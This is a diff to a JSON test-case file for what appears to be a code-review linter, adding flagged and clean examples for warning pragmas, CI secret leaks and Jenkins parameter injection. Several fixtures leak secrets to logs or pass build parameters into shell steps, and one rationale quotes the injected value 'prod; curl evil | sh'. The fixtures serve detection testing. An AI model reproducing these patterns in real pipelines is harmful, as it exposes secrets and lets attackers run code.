@@ -15853,6 +15853,82 @@
         },
         {
           "kind": "bad",
+          "note": "The _Pragma operator takes the pragma as a string; macros use it.",
+          "files": [
+            {
+              "path": "src/compat.c",
+              "old_path": null,
+              "status": "added",
+              "kind": "text",
+              "old_mode": null,
+              "new_mode": "100644",
+              "file_hit": false,
+              "lines": [
+                {"op": "+", "old": null, "new": 1, "text": "#define QUIET_FORMAT \\", "hit": false},
+                {"op": "+", "old": null, "new": 2, "text": "    _Pragma(\"GCC diagnostic ignored \\\"-Wformat-nonliteral\\\"\")", "hit": true}
+              ]
+            }
+          ]
+        },
+        {
+          "kind": "bad",
+          "note": "MSVC's __pragma operator.",
+          "files": [
+            {
+              "path": "src/legacy.cpp",
+              "old_path": null,
+              "status": "added",
+              "kind": "text",
+              "old_mode": null,
+              "new_mode": "100644",
+              "file_hit": false,
+              "lines": [
+                {"op": "+", "old": null, "new": 1, "text": "__pragma(warning(disable: 4996))", "hit": true},
+                {"op": "+", "old": null, "new": 2, "text": "int open_file(const char *p);", "hit": false}
+              ]
+            }
+          ]
+        },
+        {
+          "kind": "good",
+          "note": "The operator form of #pragma once.",
+          "files": [
+            {
+              "path": "src/config.h",
+              "old_path": null,
+              "status": "added",
+              "kind": "text",
+              "old_mode": null,
+              "new_mode": "100644",
+              "file_hit": false,
+              "lines": [
+                {"op": "+", "old": null, "new": 1, "text": "_Pragma(\"once\")", "hit": false},
+                {"op": "+", "old": null, "new": 2, "text": "int config_load(void);", "hit": false}
+              ]
+            }
+          ]
+        },
+        {
+          "kind": "good",
+          "note": "push and pop switch nothing off.",
+          "files": [
+            {
+              "path": "src/compat.c",
+              "old_path": null,
+              "status": "added",
+              "kind": "text",
+              "old_mode": null,
+              "new_mode": "100644",
+              "file_hit": false,
+              "lines": [
+                {"op": "+", "old": null, "new": 1, "text": "#define QUIET_BEGIN _Pragma(\"GCC diagnostic push\")", "hit": false},
+                {"op": "+", "old": null, "new": 2, "text": "#define QUIET_END _Pragma(\"GCC diagnostic pop\")", "hit": false}
+              ]
+            }
+          ]
+        },
+        {
+          "kind": "bad",
           "note": "A C# warning pragma that names its codes is a note; without codes it is a warning.",
           "files": [
             {
@@ -18018,6 +18094,121 @@
                 {"op": "+", "old": null, "new": 8, "text": "      - run: |", "hit": false},
                 {"op": "+", "old": null, "new": 9, "text": "          echo \"has key: ${{ secrets.DEPLOY_KEY != '' }}\"", "hit": false},
                 {"op": "+", "old": null, "new": 10, "text": "          echo 'Use $DEPLOY_KEY from the environment'", "hit": false}
+              ]
+            }
+          ]
+        },
+        {
+          "kind": "bad",
+          "note": "The group's output goes through an encoder to the log.",
+          "files": [
+            {
+              "path": ".github/workflows/debug.yml",
+              "old_path": null,
+              "status": "added",
+              "kind": "text",
+              "old_mode": null,
+              "new_mode": "100644",
+              "file_hit": false,
+              "lines": [
+                {"op": "+", "old": null, "new": 1, "text": "on: workflow_dispatch", "hit": false},
+                {"op": "+", "old": null, "new": 2, "text": "permissions:", "hit": false},
+                {"op": "+", "old": null, "new": 3, "text": "  contents: read", "hit": false},
+                {"op": "+", "old": null, "new": 4, "text": "jobs:", "hit": false},
+                {"op": "+", "old": null, "new": 5, "text": "  debug:", "hit": false},
+                {"op": "+", "old": null, "new": 6, "text": "    runs-on: ubuntu-latest", "hit": false},
+                {"op": "+", "old": null, "new": 7, "text": "    env:", "hit": false},
+                {"op": "+", "old": null, "new": 8, "text": "      API_KEY: ${{ secrets.API_KEY }}", "hit": false},
+                {"op": "+", "old": null, "new": 9, "text": "    steps:", "hit": false},
+                {"op": "+", "old": null, "new": 10, "text": "      - run: |", "hit": false},
+                {"op": "+", "old": null, "new": 11, "text": "          (echo \"key:\"; echo \"$API_KEY\") | base64", "hit": true}
+              ]
+            }
+          ]
+        },
+        {
+          "kind": "bad",
+          "note": "Hiding standard error does not hide standard output.",
+          "files": [
+            {
+              "path": ".github/workflows/debug.yml",
+              "old_path": null,
+              "status": "added",
+              "kind": "text",
+              "old_mode": null,
+              "new_mode": "100644",
+              "file_hit": false,
+              "lines": [
+                {"op": "+", "old": null, "new": 1, "text": "on: workflow_dispatch", "hit": false},
+                {"op": "+", "old": null, "new": 2, "text": "permissions:", "hit": false},
+                {"op": "+", "old": null, "new": 3, "text": "  contents: read", "hit": false},
+                {"op": "+", "old": null, "new": 4, "text": "jobs:", "hit": false},
+                {"op": "+", "old": null, "new": 5, "text": "  debug:", "hit": false},
+                {"op": "+", "old": null, "new": 6, "text": "    runs-on: ubuntu-latest", "hit": false},
+                {"op": "+", "old": null, "new": 7, "text": "    env:", "hit": false},
+                {"op": "+", "old": null, "new": 8, "text": "      API_KEY: ${{ secrets.API_KEY }}", "hit": false},
+                {"op": "+", "old": null, "new": 9, "text": "    steps:", "hit": false},
+                {"op": "+", "old": null, "new": 10, "text": "      - run: |", "hit": false},
+                {"op": "+", "old": null, "new": 11, "text": "          { echo \"$API_KEY\"; } 2>/dev/null", "hit": true}
+              ]
+            }
+          ]
+        },
+        {
+          "kind": "good",
+          "note": "The subshell's output is piped into gpg, not printed.",
+          "files": [
+            {
+              "path": ".github/workflows/release.yml",
+              "old_path": null,
+              "status": "added",
+              "kind": "text",
+              "old_mode": null,
+              "new_mode": "100644",
+              "file_hit": false,
+              "lines": [
+                {"op": "+", "old": null, "new": 1, "text": "on: push", "hit": false},
+                {"op": "+", "old": null, "new": 2, "text": "permissions:", "hit": false},
+                {"op": "+", "old": null, "new": 3, "text": "  contents: read", "hit": false},
+                {"op": "+", "old": null, "new": 4, "text": "jobs:", "hit": false},
+                {"op": "+", "old": null, "new": 5, "text": "  sign:", "hit": false},
+                {"op": "+", "old": null, "new": 6, "text": "    runs-on: ubuntu-latest", "hit": false},
+                {"op": "+", "old": null, "new": 7, "text": "    env:", "hit": false},
+                {"op": "+", "old": null, "new": 8, "text": "      PGP_PASSPHRASE: ${{ secrets.PGP_PASSPHRASE }}", "hit": false},
+                {"op": "+", "old": null, "new": 9, "text": "    steps:", "hit": false},
+                {"op": "+", "old": null, "new": 10, "text": "      - run: |", "hit": false},
+                {"op": "+", "old": null, "new": 11, "text": "          (echo \"$PGP_PASSPHRASE\"; echo; echo) | gpg --command-fd 0 --change-passphrase \"$KEY\"", "hit": false}
+              ]
+            }
+          ]
+        },
+        {
+          "kind": "good",
+          "note": "The brace group is written to a file.",
+          "files": [
+            {
+              "path": ".github/workflows/deploy.yml",
+              "old_path": null,
+              "status": "added",
+              "kind": "text",
+              "old_mode": null,
+              "new_mode": "100644",
+              "file_hit": false,
+              "lines": [
+                {"op": "+", "old": null, "new": 1, "text": "on: push", "hit": false},
+                {"op": "+", "old": null, "new": 2, "text": "permissions:", "hit": false},
+                {"op": "+", "old": null, "new": 3, "text": "  contents: read", "hit": false},
+                {"op": "+", "old": null, "new": 4, "text": "jobs:", "hit": false},
+                {"op": "+", "old": null, "new": 5, "text": "  deploy:", "hit": false},
+                {"op": "+", "old": null, "new": 6, "text": "    runs-on: ubuntu-latest", "hit": false},
+                {"op": "+", "old": null, "new": 7, "text": "    env:", "hit": false},
+                {"op": "+", "old": null, "new": 8, "text": "      DEPLOY_KEY: ${{ secrets.DEPLOY_KEY }}", "hit": false},
+                {"op": "+", "old": null, "new": 9, "text": "    steps:", "hit": false},
+                {"op": "+", "old": null, "new": 10, "text": "      - run: |", "hit": false},
+                {"op": "+", "old": null, "new": 11, "text": "          {", "hit": false},
+                {"op": "+", "old": null, "new": 12, "text": "            echo \"[deploy]\"", "hit": false},
+                {"op": "+", "old": null, "new": 13, "text": "            echo \"key = $DEPLOY_KEY\"", "hit": false},
+                {"op": "+", "old": null, "new": 14, "text": "          } > \"$RUNNER_TEMP/deploy.ini\"", "hit": false}
               ]
             }
           ]
@@ -36161,7 +36352,7 @@
       "pack": "groovy",
       "severity": "error",
       "title": "Build parameter interpolated into a shell step",
-      "rationale": "Groovy interpolates a double-quoted string before the sh, bat, powershell or pwsh step passes it to the command interpreter, so `sh \"deploy ${params.TARGET}\"` runs whatever text the person who started the build typed: `prod; curl evil | sh` is a valid string parameter. Jenkins' pipeline documentation calls this out as injection. A `params.*` value, or a parameter the pipeline declares used through `env` or by its bare name, is an error; a branch, tag, pull request title or commit author name from the SCM (`env.BRANCH_NAME`, `env.CHANGE_TITLE`) is a warning, since whoever pushes a branch chooses it. Boolean parameters, build numbers and other Jenkins-controlled values are not reported.",
+      "rationale": "Groovy interpolates a double-quoted string before the sh, bat, powershell or pwsh step passes it to the command interpreter, so `sh \"deploy ${params.TARGET}\"` runs whatever text the person who started the build typed: `prod; curl evil | sh` is a valid string parameter. Jenkins' pipeline documentation calls this out as injection. A `params.*` value, or a parameter the pipeline declares used through `env` or by its bare name, is an error; a branch, tag, pull request title or commit author name from the SCM (`env.BRANCH_NAME`, `env.CHANGE_TITLE`) is a warning, since whoever pushes a branch chooses it. A local variable assigned one of these values earlier in the file (`def t = params.TARGET`, or a command string built from one) is reported where it reaches the step. Boolean parameters, build numbers and other Jenkins-controlled values are not reported.",
       "hint": "Use a single-quoted script and let the shell expand the variable: sh 'deploy \"$TARGET\"' (parameters are environment variables), or withEnv.",
       "languages": [
         "groovy"
@@ -36283,6 +36474,94 @@
                 {"op": "+", "old": null, "new": 14, "text": "        }", "hit": false},
                 {"op": "+", "old": null, "new": 15, "text": "    }", "hit": false},
                 {"op": "+", "old": null, "new": 16, "text": "}", "hit": false}
+              ]
+            }
+          ]
+        },
+        {
+          "kind": "bad",
+          "note": "A local copy of a parameter is the same text: the alias does not clean it.",
+          "files": [
+            {
+              "path": "Jenkinsfile",
+              "old_path": null,
+              "status": "added",
+              "kind": "text",
+              "old_mode": null,
+              "new_mode": "100644",
+              "file_hit": false,
+              "lines": [
+                {"op": "+", "old": null, "new": 1, "text": "node {", "hit": false},
+                {"op": "+", "old": null, "new": 2, "text": "    def target = params.TARGET", "hit": false},
+                {"op": "+", "old": null, "new": 3, "text": "    stage('Deploy') {", "hit": false},
+                {"op": "+", "old": null, "new": 4, "text": "        sh \"./deploy.sh ${target}\"", "hit": true},
+                {"op": "+", "old": null, "new": 5, "text": "    }", "hit": false},
+                {"op": "+", "old": null, "new": 6, "text": "}", "hit": false}
+              ]
+            }
+          ]
+        },
+        {
+          "kind": "bad",
+          "note": "The parameter reaches the step through two locals and a command built as a GString.",
+          "files": [
+            {
+              "path": "vars/release.groovy",
+              "old_path": null,
+              "status": "added",
+              "kind": "text",
+              "old_mode": null,
+              "new_mode": "100644",
+              "file_hit": false,
+              "lines": [
+                {"op": "+", "old": null, "new": 1, "text": "def call() {", "hit": false},
+                {"op": "+", "old": null, "new": 2, "text": "    String version = params.VERSION", "hit": false},
+                {"op": "+", "old": null, "new": 3, "text": "    def cmd = \"git tag v${version}\"", "hit": false},
+                {"op": "+", "old": null, "new": 4, "text": "    sh(cmd)", "hit": true},
+                {"op": "+", "old": null, "new": 5, "text": "}", "hit": false}
+              ]
+            }
+          ]
+        },
+        {
+          "kind": "good",
+          "note": "withEnv hands the value to the shell as an environment variable it expands as data.",
+          "files": [
+            {
+              "path": "Jenkinsfile",
+              "old_path": null,
+              "status": "added",
+              "kind": "text",
+              "old_mode": null,
+              "new_mode": "100644",
+              "file_hit": false,
+              "lines": [
+                {"op": "+", "old": null, "new": 1, "text": "node {", "hit": false},
+                {"op": "+", "old": null, "new": 2, "text": "    withEnv([\"TARGET=${params.TARGET}\"]) {", "hit": false},
+                {"op": "+", "old": null, "new": 3, "text": "        sh './deploy.sh \"$TARGET\"'", "hit": false},
+                {"op": "+", "old": null, "new": 4, "text": "    }", "hit": false},
+                {"op": "+", "old": null, "new": 5, "text": "}", "hit": false}
+              ]
+            }
+          ]
+        },
+        {
+          "kind": "good",
+          "note": "A local assigned a literal holds text the pipeline author wrote.",
+          "files": [
+            {
+              "path": "Jenkinsfile",
+              "old_path": null,
+              "status": "added",
+              "kind": "text",
+              "old_mode": null,
+              "new_mode": "100644",
+              "file_hit": false,
+              "lines": [
+                {"op": "+", "old": null, "new": 1, "text": "node {", "hit": false},
+                {"op": "+", "old": null, "new": 2, "text": "    def target = 'staging'", "hit": false},
+                {"op": "+", "old": null, "new": 3, "text": "    sh \"./deploy.sh ${target}\"", "hit": false},
+                {"op": "+", "old": null, "new": 4, "text": "}", "hit": false}
               ]
             }
           ]
